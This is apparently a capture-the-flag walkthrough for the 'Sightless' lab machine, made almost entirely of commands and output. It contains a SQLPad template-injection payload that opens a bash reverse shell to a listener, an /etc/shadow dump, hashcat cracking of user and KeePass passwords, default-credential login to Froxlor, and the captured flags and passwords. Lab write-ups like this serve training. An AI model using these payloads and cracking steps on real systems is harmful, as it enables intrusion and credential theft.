@@ -1,0 +1,274 @@
+-----------
+Sightless
+-----------
+
+
+sudo nmap 10.129.231.103 -n -Pn -p- -A --min-rate 4000
+
+...
+PORT   STATE SERVICE VERSION
+21/tcp open  ftp
+| fingerprint-strings:
+|   GenericLines:
+|     220 ProFTPD Server (sightless.htb FTP Server) [::ffff:10.129.231.103]
+|     Invalid command: try being more creative
+|_    Invalid command: try being more creative
+22/tcp open  ssh     OpenSSH 8.9p1 Ubuntu 3ubuntu0.10 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 c9:6e:3b:8f:c6:03:29:05:e5:a0:ca:00:90:c9:5c:52 (ECDSA)
+|_  256 9b:de:3a:27:77:3b:1b:e1:19:5f:16:11:be:70:e0:56 (ED25519)
+80/tcp open  http    nginx 1.18.0 (Ubuntu)
+|_http-title: Did not follow redirect to http://sightless.htb/
+|_http-server-header: nginx/1.18.0 (Ubuntu)
+1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :
+SF-Port21-TCP:V=7.95%I=7%D=11/30%Time=6B0D346A%P=x86_64-pc-linux-gnu%r(Gen
+SF:ericLines,A3,"220\x20ProFTPD\x20Server\x20\(sightless\.htb\x20FTP\x20Se
+SF:rver\)\x20\[::ffff:10\.129\.231\.103\]\r\n500\x20Invalid\x20command:\x2
+SF:0try\x20being\x20more\x20creative\r\n500\x20Invalid\x20command:\x20try\
+SF:x20being\x20more\x20creative\r\n");
+Device type: general purpose
+Running: Linux 5.X
+OS CPE: cpe:/o:linux:linux_kernel:5
+OS details: Linux 5.0 - 5.14
+Network Distance: 2 hops
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+TRACEROUTE (using port 5900/tcp)
+HOP RTT     ADDRESS
+1   6.97 ms 10.10.14.1
+2   7.52 ms 10.129.231.103
+
+OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 74.67 seconds
+--------------------------------------------------------------------------------------------------------------
+
+echo 10.129.231.103 sightless.htb sqlpad.sightless.htb | sudo tee -a /etc/hosts
+--------------------------------------------------------------------------------------------------------------
+
+sudo nc -lvnp 443
+---
+
+create New connection
+
+{{ process.mainModule.require('child_process').exec('bash -c "bash -i >& /dev/tcp/10.10.14.39/443 0>&1"') }}
+--------------------------------------------------------------------------------------------------------------
+
+Listening on 0.0.0.0 443
+...
+root@c184118df0a6:/var/lib/sqlpad# whoami
+root
+---
+
+cat /etc/shadow
+
+root:$6$jn8fwk6LVJ9IYw30$qwtrfWTITUro8fEJbReUc7nXyx2wwJsnYdZYm9nMQDHP8SYm33uisO9gZ20LGaepC3ch6Bb2z/lEpBM90Ra4b.:19858:0:99999:7:::
+...
+michael:$6$mG3Cp2VPGY.FDE8u$KVWVIHzqTzhOSYkzJIpFc2EsgmqvPa.q2Z9bLUU6tlBWaEwuxCDEP9UFHIXNUcF2rBnsaFYuJa6DUh/pL2IJD/:19860:0:99999:7:::
+---
+
+hashcat hashes /usr/share/wordlists/rockyou.txt --user
+
+hashcat hashes --user --show
+...
+
+root:.........:blindside
+michael:.....:insaneclownposse
+----
+
+ssh michael@sightless.htb
+michael@sightless.htb's password: insaneclownposse
+Last login: Tue Sep  3 11:52:02 2024 from 10.10.14.23
+---
+
+michael@sightless:~$ cat user.txt
+9db3f6546988502c278f9f0feccc6bf8
+--------------------------------------------------------------------------------------------------------------
+
+michael@sightless:/etc/nginx/sites-enabled$ cat main
+server {
+	listen 80;
+	server_name sqlpad.sightless.htb;
+
+	location / {
+		proxy_pass http://localhost:3000;
+		proxy_set_header Host $host;
+		proxy_set_header X-Real-IP $remote_addr;
+		proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;
+	}
+}
+-----
+
+michael@sightless:/etc/nginx/sites-enabled$ cat default
+server {
+    listen *:80;
+    server_name sightless.htb;
+
+    location / {
+        root /var/www/sightless;
+        index index.html;
+    }
+
+    if ($host != sightless.htb) {
+        rewrite ^ http://sightless.htb/;
+    }
+}
+----
+
+ls -lahi /etc/apache2/sites-enabled
+total 28K
+81092 drwxr-xr-x 2 root root 4.0K Sep  3  2024 .
+80258 drwxr-xr-x 9 root root 4.0K Aug  9  2024 ..
+81135 lrwxrwxrwx 1 root root   35 May 15  2024 000-default.conf -> ../sites-available/000-default.conf
+80216 -rw-r--r-- 1 root root 1.5K Aug  2  2024 002-sqlpad.conf
+49737 -rw-r--r-- 1 root root  264 Sep  3  2024 05_froxlor_dirfix_nofcgid.conf
+49736 -rw-r--r-- 1 root root  770 Sep  3  2024 10_froxlor_ipandport_192.168.1.118.80.conf
+49738 -rw-r--r-- 1 root root  917 Sep  3  2024 34_froxlor_normal_vhost_web1.sightless.htb.conf
+49733 -rw-r--r-- 1 root root  412 Sep  3  2024 40_froxlor_diroption_666d99c49b2986e75ed93e591b7eb6c8.conf
+----
+
+cat /etc/apache2/sites-enabled/002-sqlpad.conf
+<VirtualHost *:80>
+...
+	ServerAdmin webmaster@localhost
+	ServerName sqlpad.sightless.htb
+	ServerAlias sqlpad.sightless.htb
+	# Available loglevels: trace8, ..., trace1, debug, info, notice, warn,
+	# error, crit, alert, emerg.
+	# It is also possible to configure the loglevel for particular
+	# modules, e.g.
+	#LogLevel info ssl:warn
+	ProxyPreserveHost On
+	ProxyPass         / http://127.0.0.1:3000/
+	ProxyPassReverse  / http://127.0.0.1:3000/
+
+	ErrorLog ${APACHE_LOG_DIR}/error.log
+	CustomLog ${APACHE_LOG_DIR}/access.log combined
+
+...
+</VirtualHost>
+
+# vim: syntax=apache ts=4 sw=4 sts=4 sr noet
+----
+
+cat /etc/apache2/sites-enabled/000-default.conf
+<VirtualHost 127.0.0.1:8080>
+....
+
+	ServerAdmin webmaster@localhost
+	DocumentRoot /var/www/html/froxlor
+	ServerName admin.sightless.htb
+	ServerAlias admin.sightless.htb
+	# Available loglevels: trace8, ..., trace1, debug, info, notice, warn,
+	# error, crit, alert, emerg.
+	# It is also possible to configure the loglevel for particular
+	# modules, e.g.
+	#LogLevel info ssl:warn
+
+	ErrorLog ${APACHE_LOG_DIR}/error.log
+	CustomLog ${APACHE_LOG_DIR}/access.log combined
+
+....
+</VirtualHost>
+
+# vim: syntax=apache ts=4 sw=4 sts=4 sr noet
+----
+
+ss -ltnp
+State                 Recv-Q                Send-Q                               Local Address:Port                                Peer Address:Port               Process
+LISTEN                0                     4096                                     127.0.0.1:3000                                     0.0.0.0:*
+LISTEN                0                     4096                                 127.0.0.53%lo:53                                       0.0.0.0:*
+LISTEN                0                     10                                       127.0.0.1:43977                                    0.0.0.0:*
+LISTEN                0                     4096                                     127.0.0.1:39111                                    0.0.0.0:*
+LISTEN                0                     70                                       127.0.0.1:33060                                    0.0.0.0:*
+LISTEN                0                     128                                        0.0.0.0:22                                       0.0.0.0:*
+LISTEN                0                     511                                        0.0.0.0:80                                       0.0.0.0:*
+LISTEN                0                     511                                      127.0.0.1:8080                                     0.0.0.0:*
+LISTEN                0                     5                                        127.0.0.1:35929                                    0.0.0.0:*
+LISTEN                0                     151                                      127.0.0.1:3306                                     0.0.0.0:*
+LISTEN                0                     128                                           [::]:22                                          [::]:*
+LISTEN                0                     128                                              *:21                                             *:*
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+sshpass -p insaneclownposse ssh michael@sightless.htb -L 8080:localhost:8080
+---
+
+curl 'http://admin.sightless.htb:8080/index.php' \
+  -H 'Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7' \
+  -H 'Cache-Control: max-age=0' \
+  -H 'Connection: keep-alive' \
+  -H 'Content-Type: application/x-www-form-urlencoded' \
+  -H 'Cookie: PHPSESSID=8p6mp6ll3ssr483p3g11ipoaml' \
+  -H 'Origin: http://admin.sightless.htb:8080' \
+  -H 'Referer: http://admin.sightless.htb:8080/index.php' \
+  -H 'Upgrade-Insecure-Requests: 1' \
+  -H 'User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) HeadlessChrome/125.0.6422.60 Safari/537.36' \
+  --data-raw 'loginname=admin&password=admin&dologin=' \
+  --insecure
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+update password for ftpuser web1
+ ---
+
+lftp sightless.htb
+---
+
+lftp sightless.htb:~> login web1 Password
+---
+
+lftp web1@sightless.htb:~> ls
+ls: Fatal error: Certificate verification: The certificate is NOT trusted. The certificate issuer is unknown.  (A1:4B:95:93:0A:CF:15:CD:DD:52:68:ED:DB:5B:92:ED:F0:F3:3C:69)
+---
+lftp web1@sightless.htb:~> set ssl:verify-certificate no
+--
+
+lftp web1@sightless.htb:~> ls
+drwxr-xr-x   3 web1     web1         4096 May 17  2024 goaccess
+-rw-r--r--   1 web1     web1         8376 Mar 29  2024 index.html
+---
+
+...
+lftp web1@sightless.htb:/goaccess/backup> get Database.kdb
+5292 bytes transferred
+lftp web1@sightless.htb:/goaccess/backup> exit
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+keepass2john Database.kdb | tee Database.kdb.hash
+
+Inlining Database.kdb
+Database.kdb:$keepass$*1*600000*0*6a92df8eddaee09f5738d10aadeec391*29b2b65a0a618
+6a62814d75c0f9531698bb5b42312e9cf837e3ceeade7b89e85*f546cac81b88893d598079d95def
+2be5*9083771b911d42b1b9192265d07285e590f3c2f224c9aa792fc57967d04e2a70*1*5168*14b
+...
+0c5db39617d216025c874c08952a97c01fadfe6d65c0a54b9ddaa2b53e928ea11f2831884
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+hashcat Database.kdb.hash /usr/share/wordlists/rockyou.txt --user -m 13400
+
+password: bulldogs
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+kpcli --kdb Database.kdb
+Provide the master password: *************************
+
+KeePass CLI (kpcli) v3.8.1 is ready for operation.
+Type 'help' for a description of available commands.
+Type 'help <command>' for details on individual commands.
+
+kpcli:/> attach General/sightless.htb/Backup/ssh
+Atchm: id_rsa (3428 bytes)
+Choose: (a)dd/(e)xport/(d)elete/(c)ancel/(F)inish?
+Path to file: /home/scandice/.ssh/id_rsa
+---
+
+dos2unix ~/.ssh/id_rsa
+---
+
+vim --clean ~/.ssh/id_rsa
+---
+
+ssh -o "StrictHostKeyChecking no" -i ~/.ssh/id_rsa root@1sightless.htb
+---
+
+root@sightless:~# cat /root/root.txt
+c786f0bc30081c8e75818c2fe1494410
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
